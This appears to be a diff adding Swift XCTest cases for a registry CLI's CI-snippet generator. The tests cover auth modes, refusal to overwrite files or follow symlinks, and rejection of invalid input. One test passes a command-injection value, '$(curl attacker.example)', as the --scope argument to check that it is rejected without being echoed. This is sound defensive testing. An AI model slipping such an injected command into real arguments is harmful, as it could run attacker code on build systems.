@@ -1,0 +1,85 @@
+import ArgumentParser
+import Foundation
+import RegistryCore
+import XCTest
+@testable import RegistryCLI
+
+final class CICommandTests: XCTestCase {
+    private func run(_ arguments: [String]) throws -> (out: String, notes: [String]) {
+        var out = ""
+        var notes: [String] = []
+        try CIGenerate.parse(arguments).execute(output: { out += $0 }, note: { notes.append($0) })
+        return (out, notes)
+    }
+
+    /// 표준 출력의 본문은 Core 의 출력과 같고, 완료 기준의 세 요소를 담는다.
+    func testEveryPlatformAndAuthModePrintsTheCoreOutput() throws {
+        for platform in CIPlatform.allCases {
+            for (argument, mode, secret) in [("token", CIAuthMode.registryToken, "SWIFTPM_REGISTRY_TOKEN"),
+                                             ("netrc", .netrcData, "SWIFTPM_NETRC_DATA")] {
+                let result = try run(["--platform", platform.rawValue, "--auth", argument, "--registry-url", "https://registry.example.com",
+                                      "--scope", "acme", "--signing-certificate", "certs/signer.der", "--signing-key", "certs/signer.key"])
+                let expected = try CISnippetGenerator.generate(CISnippetInput(
+                    platform: platform, authMode: mode, registryURL: "https://registry.example.com", scope: "acme",
+                    signing: CISigningOptions(certificatePath: "certs/signer.der", keyPath: "certs/signer.key")))
+                XCTAssertEqual(result.out, expected.map(\.body).joined(), "\(platform) \(argument)")
+                XCTAssertTrue(result.out.contains(secret))
+                XCTAssertTrue(result.out.contains("certs/signer.der") && result.out.contains("certs/signer.key"))
+                XCTAssertTrue(result.out.contains("swiftregistry mirror check --deny-public-host"))
+                XCTAssertTrue(result.notes.contains { $0.hasPrefix("주의: ") })
+            }
+        }
+    }
+
+    func testWritesFilesAndRefusesToOverwrite() throws {
+        let root = FileManager.default.temporaryDirectory.appendingPathComponent(UUID().uuidString)
+        defer { try? FileManager.default.removeItem(at: root) }
+        let arguments = ["--platform", "xcodeCloud", "--registry-url", "https://registry.example.com",
+                         "--package-path", "Apps/iOS", "-o", root.path]
+        let first = try run(arguments)
+        XCTAssertEqual(first.out, "")
+        let clone = root.appendingPathComponent("Apps/iOS/ci_scripts/ci_post_clone.sh")
+        XCTAssertTrue(try String(contentsOf: clone, encoding: .utf8).contains("swiftregistry login"))
+        XCTAssertEqual(try FileManager.default.attributesOfItem(atPath: clone.path)[.posixPermissions] as? Int, 0o755)
+
+        // 이미 있으면 쓰지 않는다.
+        try Data("mine".utf8).write(to: clone)
+        XCTAssertThrowsError(try run(arguments)) { XCTAssertEqual($0 as? ExitCode, .failure) }
+        XCTAssertEqual(try String(contentsOf: clone, encoding: .utf8), "mine")
+        _ = try run(arguments + ["--force"])
+        XCTAssertNotEqual(try String(contentsOf: clone, encoding: .utf8), "mine")
+
+        // 끊어진 심볼릭 링크도 «이미 있는 것»이다 — 따라가서 링크가 가리키는 곳에 쓰지 않는다.
+        let outside = root.appendingPathComponent("outside.sh")
+        try FileManager.default.removeItem(at: clone)
+        try FileManager.default.createSymbolicLink(at: clone, withDestinationURL: outside)
+        XCTAssertThrowsError(try run(arguments))
+        XCTAssertFalse(FileManager.default.fileExists(atPath: outside.path))
+        // --force 는 링크를 지우고 그 자리에 파일을 만든다(링크의 대상은 건드리지 않는다).
+        _ = try run(arguments + ["--force"])
+        XCTAssertFalse(FileManager.default.fileExists(atPath: outside.path))
+        XCTAssertEqual(try FileManager.default.attributesOfItem(atPath: clone.path)[.type] as? FileAttributeType, .typeRegular)
+
+        // 경로 중간의 디렉터리가 링크면 --force 로도 쓰지 않는다(출력 디렉터리 밖으로 나간다).
+        let elsewhere = FileManager.default.temporaryDirectory.appendingPathComponent(UUID().uuidString)
+        try FileManager.default.createDirectory(at: elsewhere, withIntermediateDirectories: true)
+        defer { try? FileManager.default.removeItem(at: elsewhere) }
+        let scripts = root.appendingPathComponent("Apps/iOS/ci_scripts")
+        try FileManager.default.removeItem(at: scripts)
+        try FileManager.default.createSymbolicLink(at: scripts, withDestinationURL: elsewhere)
+        XCTAssertThrowsError(try run(arguments + ["--force"])) { XCTAssertEqual($0 as? ExitCode, .failure) }
+        XCTAssertEqual(try FileManager.default.contentsOfDirectory(atPath: elsewhere.path), [])
+    }
+
+    func testInvalidInputFailsWithoutEchoingIt() throws {
+        var notes: [String] = []
+        let command = try CIGenerate.parse(["--platform", "jenkins", "--registry-url", "https://registry.example.com",
+                                            "--scope", "$(curl attacker.example)"])
+        XCTAssertThrowsError(try command.execute(output: { _ in XCTFail("no output expected") }, note: { notes.append($0) })) {
+            XCTAssertEqual($0 as? ExitCode, .failure)
+        }
+        XCTAssertFalse(notes.joined().contains("attacker.example"))
+        XCTAssertThrowsError(try CIGenerate.parse(["--platform", "travis", "--registry-url", "https://registry.example.com"]))
+        XCTAssertThrowsError(try CIGenerate.parse(["--platform", "jenkins", "--auth", "password", "--registry-url", "https://registry.example.com"]))
+    }
+}
